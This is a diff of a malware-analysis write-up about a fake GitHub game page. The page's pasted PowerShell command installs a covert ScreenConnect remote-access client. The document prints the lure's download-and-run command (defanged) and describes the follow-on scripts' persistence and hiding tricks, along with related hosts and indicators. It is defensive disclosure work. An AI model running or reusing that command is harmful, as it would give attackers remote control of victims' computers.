@@ -14,13 +14,13 @@ ScreenConnect is a legitimate product that support teams use to reach computers 
 
 ## The lure
 
-I found the page on 2026-12-11. The account and the repository were both created on 2026-12-05. It has a title, a cover picture and system requirements, and near the top a box headed "Quick Install (PowerShell)".
+I found the page on 2026-12-11, and the account and the repository behind it were both created on 2026-12-05. The page has a title, a cover picture and system requirements, and near the top a box headed "Quick Install (PowerShell)".
 
 ![github repository page with a command marked in red and the words animal crossing new horizons underlined](images/68f0964f8cb6.png)
 
 *The GitHub page on 2026\-12\-11\. \(1\) The command to paste\. \(2\) The box names another game\. The host is live in the picture\, so don\'t open it*
 
-The box says the game will start from the desktop, but it names Animal Crossing New Horizons. The text was probably reused from another page. A second GitHub page with the name of a Pokémon game pointed at the same host and was already gone when I checked it, and on 2026-12-23 two more repositories had a README command with this host.
+The box says the game will start from the desktop, but the game it names is Animal Crossing New Horizons. The text was probably reused from another page. A second GitHub page with the name of a Pokémon game pointed at the same host and was already gone when I checked it, and on 2026-12-23 two more repositories had a README command with this host.
 
 This is the command:
 
@@ -28,19 +28,19 @@ This is the command:
 "game";iex (irm cmcfd[.]stream?t=setup)
 ```
 
-`irm` downloads a text and `iex` runs it as PowerShell. The word "game" at the start does nothing except print itself. The page asks for an administrator window, so for a visitor who follows it the downloaded script runs with administrator rights.
+`irm` downloads a text and `iex` runs it as PowerShell, while the word "game" at the start does nothing except print itself. The page asks for an administrator window, so for a visitor who follows it the downloaded script runs with administrator rights.
 
 ## The scripts
 
-I ran the first script once in a sandbox that logs any attempt to start another program and doesn't carry it out. The first script is 653 bytes long, downloads a second script from the same host, saves it and tries to start it.
+The first script, 653 bytes long, downloads a second script from the same host, saves it and tries to start it. This first script ran once, in a sandbox that logs any attempt to start another program and doesn't carry it out.
 
 ![code editor with the first script and red bars on the lines that download\, save and start the second script](images/fa4c05121924.png)
 
 *The whole first script in a code editor\, address defanged\. The red bars and the notes at the ends of the lines are added*
 
-I read the second script without running it. It is more than 3,000 lines long. If it doesn't have administrator rights, it copies itself to a temporary folder and starts again, and it keeps asking after every refusal. Then it downloads an installer from another host, `sc[.]cmcfd[.]us`, and runs it without a window.
+That second script is more than 3,000 lines long and was read, not run. If it doesn't have administrator rights, it copies itself to a temporary folder and starts again, and it keeps asking after every refusal. Then it downloads an installer from another host, `sc[.]cmcfd[.]us`, and runs it without a window.
 
-Once its own client is installed, the script looks for other ScreenConnect clients and uninstalls them. It knows its own by a fixed code, `85bd2f1a18c85ac2`. A company's own support client could be removed too: the script spares only its own code and any code on a second list, and what fills that list was not established.
+Once its own client is installed, the script looks for other ScreenConnect clients and uninstalls them. It knows its own by a fixed code, `85bd2f1a18c85ac2`, and spares only that code and any code on a second list, so a company's own support client could be removed too. What fills that list was not established.
 
 It also sets `SystemComponent` to 1 on its client's uninstall entry. Windows leaves entries with that value out of the list of installed programs, so somebody who looks there won't see it.
 
@@ -52,7 +52,7 @@ The script leaves antivirus and firewall settings alone, and the client's own se
 
 ## The payload
 
-I unpacked the installer on an analysis machine and did not run it. Inside is a ScreenConnect client, version 25.2.4.9229. The main programs and two of the libraries carry ConnectWise signatures that were valid when the files were signed, and no sign was found that the program code was changed. The other libraries and the setup helpers carry no such signature. The files were not compared with a copy from ConnectWise, and it was not checked whether the signing certificates were revoked later. The installer around them is unsigned, so the signatures say nothing about who chose its settings.
+The installer, unpacked on an analysis machine and not run, holds a ScreenConnect client, version 25.2.4.9229. The main programs and two of the libraries carry ConnectWise signatures that were valid when the files were signed, and no sign was found that the program code was changed. The other libraries and the setup helpers carry no such signature. The files were not compared with a copy from ConnectWise, and it was not checked whether the signing certificates were revoked later. The installer around them is unsigned, so the signatures say nothing about who chose its settings.
 
 The client is preset to call `relay[.]cmcfd[.]us` on port 8041 and to accept a connection when nobody is at the computer.
 
@@ -72,9 +72,9 @@ The client runs as a Windows service named `ScreenConnect Client (85bd2f1a18c85a
 
 The attack uses three host names, and on 2026-12-11 all three resolved to `185.161.209[.]195`. The two domains behind them, `cmcfd[.]stream` and `cmcfd[.]us`, were registered through Cloudflare on 2026-12-01 and use the same two name servers. They were probably bought together, but the records don't show by whom.
 
-The name is unusual, so I searched for it. That led to `cmcfd[.]cfd`, registered one day earlier through a different registrar and hosted at a different address, `2.26.150[.]12`. On 2026-12-11 it answered the same `?t=setup` request with a short PowerShell script that fetches a second one, and that second script is written to download a password-protected archive, `/assets/2.zip`, and to start the program inside. From the parts of that program that were read, without running it, I judge it to be a loader that takes orders from a server. The main server named in it, `moooooooooooops[.]cv`, was registered on 2026-11-22 and was not contacted.
+The name is unusual, and a search for it led to `cmcfd[.]cfd`, registered one day earlier through a different registrar and hosted at a different address, `2.26.150[.]12`. On 2026-12-11 it answered the same `?t=setup` request with a short PowerShell script that fetches a second one, and that second script is written to download a password-protected archive, `/assets/2.zip`, and to start the program inside. From the parts of that program that were read, without running it, I judge it to be a loader that takes orders from a server. The main server named in it, `moooooooooooops[.]cv`, was registered on 2026-11-22 and was not contacted.
 
-The path of the archive makes a better pivot than the name. This is the search on urlscan.io:
+The path of that archive makes a better pivot than the name, and this is the search for it on urlscan.io:
 
 ```
 filename:"assets/2.zip"
@@ -141,7 +141,7 @@ These rows come from reading the ScreenConnect scripts and the installer and don
 
 ## Unknowns
 
-I did not run the second script or the installer, and I did not contact the remote-control service, so the steps after the first script come from reading the code. For the second group the scripts and part of one program were read, and it is not known what either group did on any computer that ran the command. I don't know who runs these hosts or how many people ran the command. When its counters were read on 2026-12-17, the repository had no stars, forks or watchers, and GitHub shows page views only to people with write access.
+The second script and the installer were not run and the remote-control service was not contacted, so the steps after the first script come from reading the code. For the second group the scripts and part of one program were read, and it is not known what either group did on any computer that ran the command. I don't know who runs these hosts or how many people ran the command. When its counters were read on 2026-12-17, the repository had no stars, forks or watchers, and GitHub shows page views only to people with write access.
 
 ## Notes
 
